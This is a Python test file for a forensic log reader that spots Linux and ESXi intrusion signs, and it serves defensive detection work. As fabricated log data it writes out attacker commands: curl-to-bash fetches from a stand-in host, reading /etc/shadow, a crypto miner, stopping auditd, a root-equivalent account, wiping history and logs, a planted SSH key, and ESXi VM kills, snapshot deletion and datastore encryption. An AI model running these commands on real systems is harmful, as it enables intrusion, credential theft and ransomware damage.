@@ -1,0 +1,296 @@
+"""Linux and VMware ESXi records: docs/evidence/linux.js, the files docs/evidence/linux.make.js writes, and what the
+worker makes of a whole collection of them.
+
+Everything in them is made up (tests/evidence_linux.js has them all) and an attack is only its text in a log. Every
+command that must be noticed has ordinary ones beside it that must not be.
+"""
+from __future__ import annotations
+
+import gzip
+import io
+import json
+import shutil
+import subprocess
+import tarfile
+import tempfile
+import unittest
+from datetime import datetime, timezone
+from functools import lru_cache
+from pathlib import Path
+
+ROOT = Path(__file__).resolve().parent.parent
+T = int(datetime(2026, 3, 13, 23, 41, tzinfo=timezone.utc).timestamp())
+YEAR = int(datetime(2025, 12, 31, 23, 50, tzinfo=timezone.utc).timestamp())
+OUT = "203.0.113.66"
+LOCAL = " This is the machine's local time, not UTC: its time zone is not in this collection, so it can be hours out against the other records."
+
+
+@lru_cache(maxsize=None)
+def node(*what: str):
+    """Runs the harness once for each part of it. Skips when Node is older than 20."""
+    done = subprocess.run(["node", str(ROOT / "tests" / "evidence_linux.js"), str(ROOT), *what], capture_output=True, text=True, encoding="utf-8", timeout=600)
+    if done.returncode == 3:
+        raise unittest.SkipTest("Node is older than 20")
+    if done.returncode:
+        raise AssertionError(done.stderr[:2000])
+    return json.loads(done.stdout)
+
+
+@unittest.skipUnless(shutil.which("node"), "Node is not installed")
+class LinuxRecords(unittest.TestCase):
+    @classmethod
+    def setUpClass(cls):
+        cls.out = node("read")
+        cls.results = cls.out["results"]
+
+    def events(self, name, *parts, since=T):
+        return [tuple([e["t"] - since, e["kind"]] + [e.get(p) or "" for p in parts]) for e in self.results[name].get("events", [])]
+
+    def notes(self, name):
+        return " ".join(self.results[name].get("notes", []))
+
+    def test_what_each_file_is(self):
+        self.assertEqual({
+            "auth": "Sign-in log (auth.log)", "secureNew": "Sign-in log (secure)", "esxiAuth": "ESXi sign-in log (auth.log)", "newYear": "Sign-in log (auth.log)", "twoYears": "Sign-in log (auth.log)", "noDate": "Sign-in log (auth.log)",
+            "audit": "Linux audit log", "shutdown": "Linux audit log", "bash": "bash history", "plain": "bash history", "zsh": "zsh history", "fish": "fish history", "pastedKey": "bash history", "empty": "bash history",
+            "shell": "ESXi shell log", "shell8": "ESXi shell log", "hostd": "ESXi host log (hostd)", "vobd": "ESXi events log (vobd)",
+        }, {name: r["what"] for name, r in self.results.items()})
+        self.assertEqual([True] * 8, self.out["knows"])
+        self.assertEqual([False] * 6, self.out["not"])
+
+    def test_other_files_are_left_alone(self):
+        for name, got in self.out["other"].items():
+            self.assertIsNone(got[0], name)
+
+    def test_no_secret_is_shown(self):
+        self.assertEqual([], self.out["secrets"])
+
+    def test_windows_line_ends_read_the_same(self):
+        self.assertEqual([], self.out["lineEnds"])
+
+    def test_sign_ins(self):
+        got = self.events("auth", "who", "host", "detail")
+        self.assertEqual((-300, "logon-failed", "root", OUT, f"From {OUT}, wrong password"), got[0])
+        self.assertEqual((-200, "logon-failed", "oracle", OUT, f"From {OUT}, wrong password and no such account"), got[3])
+        self.assertEqual((0, "logon", "deploy", OUT, f"From {OUT}, with a password"), got[4])
+        self.assertTrue(got[5][4].startswith("From 10.0.0.4, with a key (ED25519 SHA256:"))
+        # "message repeated 4 times" is four tries, and a job run by cron is no sign-in.
+        self.assertEqual(4, sum(1 for e in got if e[3] == "198.51.100.23"))
+        self.assertEqual(2, sum(1 for e in got if e[1] == "logon"))
+
+    def test_sudo_su_and_accounts(self):
+        got = {e[0]: e[1:] for e in self.events("auth", "what", "who", "command")}
+        self.assertEqual(("process", "Ran a command as root (sudo)", "deploy", "/usr/bin/systemctl stop auditd"), got[20])
+        self.assertEqual("/usr/bin/mysql -uroot -p(hidden) shop", got[21][3])
+        self.assertEqual(("account", "Account made with the rights of root", "sysd", ""), got[30])
+        self.assertEqual("service-account", got[31][0])  # nobody can sign in to it
+        self.assertEqual(("group", "Put in sudo, a group with extra rights", "sam", ""), got[32])
+        self.assertEqual("Put in the group video", got[33][1])
+        self.assertEqual(("explicit-logon", "Switched to root (su)", "deploy", ""), got[40])
+        self.assertEqual(("logon-failed", "Switching account failed (su)", "sam", ""), got[41])
+        self.assertEqual("Refused to run a command as root", got[42][1])
+        self.assertEqual(("account", "Password changed", "sam", ""), got[43])
+
+    def test_every_way_of_writing_the_time_gives_the_same(self):
+        self.assertEqual(self.events("auth", "what", "who", "detail"), self.events("secureNew", "what", "who", "detail"))
+        self.assertTrue(all(e.get("local") for e in self.results["auth"]["events"]))
+        self.assertFalse(any(e.get("local") for name in ("secureNew", "esxiAuth", "audit") for e in self.results[name]["events"]))
+        self.assertIn("local time", self.notes("auth"))
+        self.assertNotIn("local time", self.notes("secureNew"))
+
+    def test_a_log_that_goes_over_new_year(self):
+        self.assertEqual([-86400 * 40, 0, 1200], [e[0] for e in self.events("newYear", since=YEAR)])
+        self.assertIn("leave the year out", self.notes("newYear"))
+        # A second New Year nearly comes round, and the clock is put back ten days in between.
+        self.assertEqual([-86400 * 20, 3600], [e[0] for e in self.events("twoYears", since=YEAR)])
+
+    def test_a_log_with_no_year_and_no_file_time_has_no_dates(self):
+        r = self.results["noDate"]
+        self.assertNotIn("events", r)
+        self.assertEqual("Log lines with no year", r["lists"][0]["title"])
+        said = [row["text"][:15] for row in r["lists"][0]["rows"]]
+        self.assertEqual(sorted(said, reverse=True), said)  # newest first, whatever kind each is
+        self.assertTrue(r["lists"][0]["rows"][-1]["text"].startswith("Mar 13 23:36:00  SSH sign-in failed, root"))
+        self.assertIn("they have no dates", self.notes("noDate"))
+
+    def test_the_audit_log(self):
+        self.assertEqual([
+            (0, "process", "Program started as root", "deploy", "cat /etc/shadow", "creds"), (1, "process", "Program started", "root", "bash -c 'curl -s http://203.0.113.66/a | sh'", "fetch-run"),
+            (2, "process", "Program started", "account number 1000", "ls -la", ""), (3, "process", "Program started", "root", "mysql -u root -p(hidden) shop", ""),
+            (4, "logon-failed", "SSH sign-in failed", "root", "", ""), (5, "logon", "Signed in over SSH", "deploy", "", ""), (6, "process", "Ran a command as root (sudo)", "deploy", "systemctl stop auditd", "guard"),
+            (7, "account", "Account made", "sysd", "", ""), (8, "setting", "SELinux was told to stop blocking", "root", "", "guard"), (10, "setting", "The audit log was switched off", "root", "", "guard"),
+            (11, "setting", "A service that protects or keeps a log was stopped", "", "", "guard"),
+        ], self.events("audit", "what", "who", "command", "sign"))
+        self.assertEqual([], self.events("shutdown"))  # every service stops when the machine does
+
+    def test_histories(self):
+        self.assertEqual([(0, "process", "root", "fetch-run", ""), (9, "process", "root", "", "")], self.events("bash", "who", "sign", "path"))
+        self.assertEqual([(0, "process", "for i in 1 2; do\necho $i\ndone", ""), (5, "process", "~/.x/xmrig -o stratum+tcp://203.0.113.9:3333", "/home/sam/.x/xmrig")], self.events("zsh", "command", "path"))
+        self.assertEqual([(0, "process", "sudo ufw disable", "guard")], self.events("fish", "command", "sign"))
+
+    def test_a_history_with_no_times_is_a_list(self):
+        r = self.results["plain"]
+        self.assertNotIn("events", r)
+        newest, older = r["lists"]
+        self.assertEqual(("Shell commands typed", "sam", 200), (newest["title"], newest["who"], len(newest["rows"])))
+        self.assertEqual(["exit", "export AWS_SECRET_ACCESS_KEY=(hidden)", "chattr +i /etc/cron.d/x"], [row["text"] for row in newest["rows"][:3]])
+        self.assertEqual([{"text": "history -c", "note": "Switches off or empties the shell's history"}], older["rows"])
+        self.assertIn("This file keeps no times", self.notes("plain"))
+        self.assertIn("newest 200 of 1,503", self.notes("plain"))
+        self.assertIn("The history is empty", self.notes("empty"))
+
+    def test_a_key_pasted_into_a_shell_is_hidden(self):
+        self.assertEqual(["EOF", "(hidden)", "cat > k <<EOF"], [row["text"] for row in self.results["pastedKey"]["lists"][0]["rows"]])
+
+    def test_esxi(self):
+        self.assertEqual([(0, "process", "root", "esxi-list"), (5, "process", "root", "esxi-stop"), (9, "process", "root", "account"), (12, "process", "root", "")], self.events("shell", "who", "sign"))
+        self.assertEqual([(0, "process", "esxi-stop")], self.events("shell8", "sign"))
+        # vCenter's own account signs in all day and is left out.
+        self.assertEqual([(0, "logon", "root", OUT), (2, "logon-failed", "root", OUT), (3, "account", "backup", "")], self.events("hostd", "who", "host"))
+        self.assertEqual([(0, "setting", "esxi-open")], self.events("vobd", "sign"))  # written twice, and one event
+
+
+@unittest.skipUnless(shutil.which("node"), "Node is not installed")
+class LinuxSigns(unittest.TestCase):
+    def test_each_command_gets_its_sign_and_ordinary_ones_none(self):
+        out = node("signs")
+        self.assertEqual([], out["wrong"])
+        self.assertGreater(out["told"], 130)
+        self.assertGreater(out["quiet"], 80)
+
+    def test_passwords_on_a_command_line_are_hidden(self):
+        out = node("signs")
+        self.assertEqual([], out["leaks"])
+        self.assertEqual([], out["changed"])  # and what only looks like one is left alone
+        self.assertGreater(out["hidden"], 50)
+
+    def test_every_sign_has_a_rule_and_every_rule_a_sign(self):
+        worker = (ROOT / "docs" / "worker.js").read_text(encoding="utf-8")
+        reader = (ROOT / "docs" / "evidence" / "linux.js").read_text(encoding="utf-8")
+        signs = {line.split('"')[1] for line in reader[reader.index("const SIGNS = ["):reader.index("function uncoded")].splitlines() if line.startswith('      ["')}
+        asked = {part.split('"')[1] for part in worker.split("pick: did")[1:]}
+        self.assertEqual(signs, asked)
+        self.assertEqual(signs, set(node("signs")["signs"]))
+
+
+@unittest.skipUnless(shutil.which("node"), "Node is not installed")
+class LinuxLook(unittest.TestCase):
+    def test_opening_a_file(self):
+        out = node("look")
+        self.assertEqual({"auth": ("lines", 27), "audit": ("lines", 28), "plain": ("commands", 1503), "zsh": ("commands", 4), "shell": ("lines", 4), "pastedKey": ("commands", 3)}, {k: (v["unit"], v["total"]) for k, v in out.items()})
+        self.assertFalse([k for k, v in out.items() if v["leak"]])
+        self.assertEqual(0, sum(v["odd"] for v in out.values()))
+        self.assertEqual("Mar 13 23:41:20 web01 sudo:   deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/systemctl stop auditd", out["auth"]["cells"][0][1])
+        self.assertEqual([[1501, 0, "chattr +i /etc/cron.d/x", "Locks a file so that it cannot be changed or deleted"], [4, 0, "history -c", "Switches off or empties the shell's history"]], out["plain"]["cells"])
+        self.assertEqual(1, out["auth"]["found"])
+
+
+@unittest.skipUnless(shutil.which("node"), "Node is not installed")
+class LinuxDamage(unittest.TestCase):
+    def test_nothing_hangs_or_crashes(self):
+        out = node("damaged")
+        self.assertEqual([], out["failed"])
+        self.assertEqual([], out["slow"])
+        self.assertEqual([], out["uneven"])  # pieces of any size give the same
+        self.assertGreater(out["runs"], 1000)
+
+    def test_long_logs_and_long_commands(self):
+        out = node("large")
+        self.assertGreater(out["size"], 30 * 1024 ** 2)
+        self.assertEqual((350000, 200000), (out["records"], out["events"]))
+        self.assertIn("Only 200,000 events are kept: 150,000 older ones were left out, failed sign-ins and ordinary commands first.", out["notes"])
+        self.assertEqual([300000, 200], out["history"][:2])
+        for name, took in out["took"].items():
+            self.assertLess(took, 20000, name)
+        self.assertLess(out["worst"][0], 1000, out["worst"][1])  # every pattern on 30,000 characters
+
+
+@unittest.skipUnless(shutil.which("node"), "Node is not installed")
+class LinuxCollections(unittest.TestCase):
+    """A UAC collection of a Linux server and the loose logs of an ESXi host, the whole way through the worker."""
+
+    @classmethod
+    def setUpClass(cls):
+        with tempfile.TemporaryDirectory() as folder:
+            made = node("make", folder)
+            body, files = "0|/tmp/.x/kworker|77|-rwxr-xr-x|0|0|900000|1773445300|1773445300|1773445300|0\n", []
+            for at, when in made["server"].items():
+                data, name = (Path(folder) / "server" / at).read_bytes(), at
+                if at.endswith("auth.log.2"):  # as logrotate leaves it, inside a tar that is gzipped itself
+                    data, name = gzip.compress(data), at + ".gz"
+                files.append(("[root]/" + name, data, when))
+                body += f"0|/{name}|{100 + len(files)}|-rw-r-----|0|0|{len(data)}|{when}|{when}|{when}|0\n"
+            files += [("uac.log", b"made up", T), ("bodyfile/bodyfile.txt", body.encode(), T)]
+            out = io.BytesIO()
+            with tarfile.open(fileobj=out, mode="w:gz") as t:
+                for name, data, when in files:
+                    info = tarfile.TarInfo(name)
+                    info.size, info.mtime = len(data), when
+                    t.addfile(info, io.BytesIO(data))
+            box = Path(folder) / "uac.tar.gz"
+            box.write_bytes(out.getvalue())
+            cls.server = node("open", f"{box}=uac-web01-linux.tar.gz")
+            cls.host = node("open", *[f"{Path(folder) / 'host' / at}=esx01/{at}" for at in made["host"]])
+
+    def found(self, got):
+        """The findings made of events: the rule, when, the account, the command and how many times."""
+        return [(f["rule"], f["when"], f["event"]["who"], f["event"]["command"], f["event"]["n"]) for f in got["findings"] if f["event"]]
+
+    def test_every_file_is_read(self):
+        self.assertEqual((7, 7), (self.server["evidence"]["kinds"]["linux"]["files"], self.server["evidence"]["kinds"]["linux"]["read"]))
+        self.assertEqual((4, 4), (self.host["evidence"]["kinds"]["linux"]["files"], self.host["evidence"]["kinds"]["linux"]["read"]))
+        self.assertEqual([], self.server["evidence"]["failed"] + self.host["evidence"]["failed"])
+        self.assertEqual("Bodyfile", self.server["evidence"]["index"])
+        self.assertEqual([["Computer name", "web01"]], [[m["label"], m["value"]] for m in self.server["evidence"]["more"]["machine"]])
+        self.assertFalse(self.server["leak"] or self.host["leak"])
+
+    def test_a_server_somebody_guessed_a_way_into(self):
+        got = self.found(self.server)
+        self.assertEqual([
+            ("ev-ssh-guessed", "2026-03-13 23:41:00", "deploy", "", 1), ("ev-ssh-outside", "2026-01-01 09:00:00", "sam", "", 1), ("ev-ssh-in", "2026-03-14 00:41:00", "sam", "", 4), ("ev-ssh-noise", "2026-03-13 23:35:50", "admin", "", 60),
+            ("ev-nix-fetch-run", "2026-03-13 23:41:20", "deploy", "curl -fsSL http://203.0.113.66/a.sh | bash", 1), ("ev-nix-fetch-run", "2026-03-09 23:42:00", "sam", "curl -fsSL https://get.docker.com | sh", 1),
+            ("ev-nix-miner", "2026-03-13 23:43:00", "deploy", "nohup /tmp/.x/kworker -o stratum+tcp://203.0.113.9:3333 &", 1), ("ev-nix-history", "2026-03-13 23:43:10", "deploy", "history -c", 1),
+            ("ev-nix-guard-off", "2026-03-13 23:42:00", "deploy", "sudo systemctl stop auditd", 3),  # the history, auth.log and the audit log: one finding
+            ("ev-nix-root", "2026-03-13 23:42:30", "deploy", "/usr/sbin/useradd -o -u 0 -p (hidden) sysd", 1), ("ev-nix-creds", "2026-03-13 23:41:30", "deploy", "bash -c 'cat /etc/shadow'", 1),
+            ("ev-logon-failed", "2026-03-13 23:32:57", "deploy", "", 40), ("ev-account", "2026-03-13 23:42:30", "sysd", "", 1),
+            ("ev-nix-typed", "2026-03-14 01:37:40", "root", "echo 'ssh-ed25519 AAAA x' >> /root/.ssh/authorized_keys", 1),
+        ], got)
+        calm = {(f["rule"], f["event"]["who"]) for f in self.server["findings"] if f["event"] and f["calm"]}
+        self.assertEqual({("ev-ssh-noise", "admin"), ("ev-nix-fetch-run", "sam")}, calm)
+
+    def test_a_sign_in_says_how_many_tries_came_first(self):
+        detail = next(f["event"]["detail"] for f in self.server["findings"] if f["rule"] == "ev-ssh-guessed")
+        self.assertEqual(f"From {OUT}, with a password, after 40 failed tries from there in the day before." + LOCAL, detail)
+
+    def test_a_program_in_a_command_joins_the_file_it_is(self):
+        said = next(f for f in self.server["findings"] if f["rule"] == "nix-hidden-tmp" and f["name"] == "kworker")
+        self.assertEqual("tmp\\.x", said["folder"])
+
+    def test_an_esxi_host_whose_machines_were_switched_off(self):
+        got = self.found(self.host)
+        self.assertEqual([
+            ("ev-ssh-outside", "root", "", 2), ("ev-nix-tmp-run", "root", "chmod +x /tmp/enc", 1), ("ev-nix-logs", "root", "rm -f /var/log/shell.log", 1), ("ev-esxi-stop", "root", "esxcli vm process kill --type=force --world-id=13", 3),
+            ("ev-esxi-encrypt", "root", "/tmp/enc /vmfs/volumes/ds1", 1), ("ev-esxi-snapshots", "root", "vim-cmd vmsvc/snapshot.removeall 4", 1), ("ev-esxi-guard-off", "root", "esxcli system settings kernel set -s execInstalledOnly -v FALSE", 1),
+            ("ev-esxi-open", "", "", 1), ("ev-esxi-list", "root", "esxcli vm process list", 1), ("ev-account", "backup", "", 1),
+        ], [(rule, who, command, n) for rule, _, who, command, n in got])
+
+    def test_the_toolkit_shows_them_where_windows_ones_are(self):
+        tools = {t[0]: t[1] for t in self.server["tools"]}
+        self.assertEqual((11, 110, 5), (tools["commands"], tools["signins"], tools["lists"]))
+        self.assertEqual(7, len(self.server["opened"]))
+        self.assertEqual(["Sign-in log (auth.log)", 4], self.server["opened"]["[root]/var/log/auth.log.2.gz"])
+        commands = self.server["commands"]
+        # "docker ps" and "apt update" are the two with nothing to say about them.
+        self.assertEqual({"Worth reading": 9, "Ordinary": 2}, {o["value"]: o["n"] for f in commands["filters"] if f["id"] == "worth" for o in f["options"]})
+
+    def test_the_ai_export_hides_the_names(self):
+        for got, names in ((self.server, ("deploy", "sysd", "web01", OUT, "198.51.100.23", "10.0.0.4")), (self.host, (OUT,))):
+            hidden, shown = got["ai"]["hidden"]["text"], got["ai"]["shown"]["text"]
+            for name in names:
+                if name != "198.51.100.23":  # its guesses look ordinary, and the export only counts those
+                    self.assertIn(name, shown)
+                self.assertNotIn(name, hidden)
+
+
+if __name__ == "__main__":
+    unittest.main()
